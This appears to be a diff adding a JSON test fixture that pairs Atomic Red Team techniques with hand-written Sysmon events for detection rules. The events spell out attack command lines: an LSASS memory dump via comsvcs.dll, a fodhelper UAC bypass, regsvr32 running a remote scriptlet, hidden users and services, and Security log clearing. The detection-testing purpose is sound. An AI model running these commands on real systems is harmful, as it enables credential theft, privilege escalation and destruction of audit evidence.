@@ -1,0 +1,118 @@
+{
+  "atomic_red_team_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+  "note": "expected_event is written by hand from what the test does. It is not a recording. A unit test checks that the rule matches it.",
+  "tests": [
+    {
+      "rule": "lolbin-memory-dump",
+      "technique": "T1003.001",
+      "guid": "2536dee2-12fb-459a-8c37-971844fa73be",
+      "name": "Dump LSASS.exe Memory using comsvcs.dll",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 1,
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\rundll32.exe\" C:\\windows\\System32\\comsvcs.dll MiniDump 700 C:\\Users\\lab\\AppData\\Local\\Temp\\lsass-comsvcs.dmp full"
+      }
+    },
+    {
+      "rule": "lsass-memory-access-v2",
+      "technique": "T1003.001",
+      "guid": "2536dee2-12fb-459a-8c37-971844fa73be",
+      "name": "Dump LSASS.exe Memory using comsvcs.dll (same test, seen from the other side)",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 10,
+        "SourceImage": "C:\\Windows\\System32\\rundll32.exe",
+        "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+        "GrantedAccess": "0x1fffff",
+        "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9c584|C:\\Windows\\System32\\KERNEL32.DLL+1c258|C:\\Windows\\SYSTEM32\\dbgcore.DLL+9447"
+      }
+    },
+    {
+      "rule": "uac-bypass-registry-hijack",
+      "technique": "T1548.002",
+      "guid": "58f641ea-12e3-499a-b684-44dee46bd182",
+      "name": "Bypass UAC using Fodhelper",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 13,
+        "Image": "C:\\Windows\\System32\\reg.exe",
+        "TargetObject": "HKU\\S-1-5-21-1-2-3-1001_Classes\\ms-settings\\shell\\open\\command\\(Default)",
+        "Details": "C:\\Windows\\System32\\cmd.exe"
+      }
+    },
+    {
+      "rule": "scheduled-task-creation",
+      "technique": "T1053.005",
+      "guid": "fec27f65-db86-4c2d-b66c-61945aee87c2",
+      "name": "Scheduled Task Startup Script",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 1,
+        "Image": "C:\\Windows\\System32\\schtasks.exe",
+        "CommandLine": "schtasks  /create /tn \"T1053_005_OnLogon\" /sc onlogon /tr \"cmd.exe /c calc.exe\""
+      }
+    },
+    {
+      "rule": "script-proxy-execution",
+      "technique": "T1218.010",
+      "guid": "c9d0c4ef-8a96-4794-a75b-3d3a5e6f2a36",
+      "name": "Regsvr32 remote COM scriptlet execution",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 1,
+        "Image": "C:\\Windows\\System32\\regsvr32.exe",
+        "CommandLine": "C:\\Windows\\system32\\regsvr32.exe  /s /u /i:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1218.010/src/RegSvr32.sct scrobj.dll"
+      }
+    },
+    {
+      "rule": "bits-job-persistence",
+      "technique": "T1197",
+      "guid": "62a06ec5-5754-47d2-bcfc-123d8314c6ae",
+      "name": "Persist, Download, & Execute",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 1,
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "CommandLine": "bitsadmin.exe  /setnotifycmdline AtomicBITS C:\\Windows\\system32\\notepad.exe NULL",
+        "ParentCommandLine": "cmd.exe /c bitsadmin.exe /create AtomicBITS"
+      }
+    },
+    {
+      "rule": "wmi-event-subscription",
+      "technique": "T1546.003",
+      "guid": "3c64f177-28e2-49eb-a799-d767b24dd1e0",
+      "name": "Persistence via WMI Event Subscription - CommandLineEventConsumer",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 20,
+        "Operation": "Created",
+        "Type": "Command Line",
+        "Destination": "C:\\Windows\\System32\\notepad.exe"
+      }
+    },
+    {
+      "rule": "service-runs-shell",
+      "technique": "T1569.002",
+      "guid": "2382dee2-a75f-49aa-9378-f52df6ed3fb1",
+      "name": "Execute a Command as a Service",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 13,
+        "TargetObject": "HKLM\\System\\CurrentControlSet\\Services\\ARTService\\ImagePath",
+        "Details": "%%COMSPEC%% /c powershell.exe -nop -w hidden -command New-Item -ItemType File C:\\art-marker.txt"
+      }
+    },
+    {
+      "rule": "hidden-local-account",
+      "technique": "T1564.002",
+      "guid": "173126b7-afe4-45eb-8680-fa9f6400431c",
+      "name": "Create Hidden User in Registry",
+      "expected_event": {
+        "Channel": "Microsoft-Windows-Sysmon/Operational", "EventID": 13,
+        "Image": "C:\\Windows\\system32\\lsass.exe",
+        "TargetObject": "HKLM\\SAM\\SAM\\Domains\\Account\\Users\\Names\\AtomicOperator$\\(Default)"
+      }
+    },
+    {
+      "rule": "event-log-cleared",
+      "technique": "T1685.005",
+      "guid": "e6abb60e-26b8-41da-8aae-0c35174b0967",
+      "name": "Clear Logs",
+      "input": { "log_name": "Security" },
+      "expected_event": { "Channel": "Security", "EventID": 1102 }
+    }
+  ]
+}
